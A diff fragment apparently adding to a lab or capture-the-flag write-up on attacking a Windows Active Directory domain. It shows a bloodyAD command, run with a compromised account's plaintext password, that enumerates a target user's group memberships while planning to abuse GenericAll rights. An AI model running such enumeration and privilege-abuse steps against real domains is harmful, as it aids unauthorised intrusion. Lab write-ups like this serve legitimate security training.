@@ -665,5 +665,23 @@ Ill use nxc to get bloodhound data
 
 `b.brown` has GenericAll on 5 different users, this means all can be compromised!
 
+3 of the 5 users arent interesting, they have no outbound and no interesting groups
 
+```python
+❯❯❯ bloodyAD --host dc01.gearvault.local -d gearvault.local -u b.brown -p 'BrowN!!!2026' get membership 'c.sanches'
+
+distinguishedName: CN=Users,CN=Builtin,DC=gearvault,DC=local
+objectSid: S-1-5-32-545
+sAMAccountName: Users
+
+distinguishedName: CN=Domain Users,CN=Users,DC=gearvault,DC=local
+objectSid: S-1-5-21-3200346375-2594283208-3089663343-513
+sAMAccountName: Domain Users
+
+distinguishedName: CN=IT-Admins,CN=Users,DC=gearvault,DC=local
+objectSid: S-1-5-21-3200346375-2594283208-3089663343-1112
+sAMAccountName: IT-Admins
+
+
+```
 
